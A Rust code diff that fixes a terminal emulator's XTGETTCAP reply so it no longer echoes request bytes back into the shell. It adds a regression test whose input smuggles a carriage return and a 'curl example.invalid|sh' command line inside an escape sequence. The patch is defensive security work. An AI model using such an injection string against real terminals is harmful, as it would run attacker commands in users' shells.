@@ -210,6 +210,9 @@ pub struct Terminal {
 
 const DEFAULT_SCROLLBACK: usize = 10_000;
 
+/// Capability names answered per XTGETTCAP request; the rest are dropped.
+const MAX_TCAP_NAMES: usize = 64;
+
 impl Terminal {
     pub fn new(cols: usize, rows: usize) -> Self {
         let cols = cols.max(2);
@@ -1578,9 +1581,19 @@ impl Perform for Terminal {
             }
             ([b'+'], 'q') => {
                 // XTGETTCAP: answer the few that matter, refuse the rest.
+                // The reply names the capability it is about, and it is
+                // read by whatever has the tty next (the shell, after
+                // `cat file`): a name is echoed only when it is hex digits,
+                // as every real request is. Anything else gets the bare
+                // refusal, so no byte of the request comes back as typing.
                 let mut out = String::new();
-                for name in data.split(|&b| b == b';') {
-                    let n = hex_decode(name).unwrap_or_default();
+                for name in data.split(|&b| b == b';').take(MAX_TCAP_NAMES) {
+                    let hex = !name.is_empty() && name.len() % 2 == 0 && name.len() <= 64 && name.iter().all(u8::is_ascii_hexdigit);
+                    let Some(name) = std::str::from_utf8(name).ok().filter(|_| hex) else {
+                        out.push_str("\x1bP0+r\x1b\\");
+                        continue;
+                    };
+                    let n = hex_decode(name.as_bytes()).unwrap_or_default();
                     let v = match n.as_str() {
                         "TN" | "name" => Some("xterm-256color".to_string()),
                         "Co" | "colors" => Some("256".to_string()),
@@ -1588,12 +1601,8 @@ impl Perform for Terminal {
                         _ => None,
                     };
                     match v {
-                        Some(v) => out.push_str(&format!(
-                            "\x1bP1+r{}={}\x1b\\",
-                            String::from_utf8_lossy(name),
-                            hex_encode(&v)
-                        )),
-                        None => out.push_str(&format!("\x1bP0+r{}\x1b\\", String::from_utf8_lossy(name))),
+                        Some(v) => out.push_str(&format!("\x1bP1+r{name}={}\x1b\\", hex_encode(&v))),
+                        None => out.push_str(&format!("\x1bP0+r{name}\x1b\\")),
                     }
                 }
                 self.respond(&out);
@@ -2177,5 +2186,33 @@ mod tests {
     fn dec_graphics_charset() {
         let t = term(10, 1, "\x1b(0lqk\x1b(B");
         assert_eq!(lines(&t)[0], "┌─┐");
+    }
+
+    /// Replies go to whatever reads the tty next: after `cat file` that is the
+    /// shell's line editor. They may hold ESC and printable ASCII, nothing
+    /// that a line editor would act on by itself (CR, LF, other controls).
+    fn inert(reply: &[u8]) -> bool {
+        reply.iter().all(|&b| b == 0x1b || (0x20..0x7f).contains(&b))
+    }
+
+    #[test]
+    fn xtgettcap_reply_never_carries_the_requests_own_bytes() {
+        // An unknown name was echoed as it came: a carriage return and a
+        // command line in it were typed into the shell.
+        let mut t = term(20, 3, "\x1bP+q\rcurl example.invalid|sh\r\x1b\\");
+        let r = t.take_responses();
+        assert!(inert(&r), "{:?}", String::from_utf8_lossy(&r));
+        assert_eq!(r, b"\x1bP0+r\x1b\\");
+        // A known name with one stray byte after its hex was echoed too.
+        let mut t = term(20, 3, "\x1bP+q544E\r\x1b\\");
+        let r = t.take_responses();
+        assert!(inert(&r), "{:?}", String::from_utf8_lossy(&r));
+        assert_eq!(r, b"\x1bP0+r\x1b\\");
+        // Real requests are hex and are answered as before, unknown ones by name.
+        let mut t = term(20, 3, "\x1bP+q544e;436f;4d73\x1b\\");
+        assert_eq!(
+            String::from_utf8(t.take_responses()).unwrap(),
+            "\x1bP1+r544e=787465726D2D323536636F6C6F72\x1b\\\x1bP1+r436f=323536\x1b\\\x1bP0+r4d73\x1b\\"
+        );
     }
 }
